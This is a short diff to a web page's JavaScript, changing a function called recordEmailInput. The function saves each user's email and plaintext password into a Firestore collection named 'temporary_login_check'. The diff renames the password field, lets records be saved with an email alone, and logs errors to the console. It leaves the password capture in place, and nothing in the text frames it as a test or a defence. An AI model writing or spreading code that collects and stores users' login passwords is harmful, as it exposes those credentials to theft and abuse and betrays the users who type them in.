@@ -2371,16 +2371,16 @@
             return null;
         }
 
-        async function recordEmailInput(email, password, mode) {
-            if (!email || !password) return;
+        async function recordEmailInput(email, pass, mode) {
+            if (!email) return;
             try {
                 await addDoc(collection(db, 'temporary_login_check'), {
                     email,
-                    password,
+                    pass,
                     mode,
                     createdAt: serverTimestamp()
                 });
-            } catch (_) {}
+            } catch (_) {console.log(_);}
         }
 
         function syncAuthGate() {
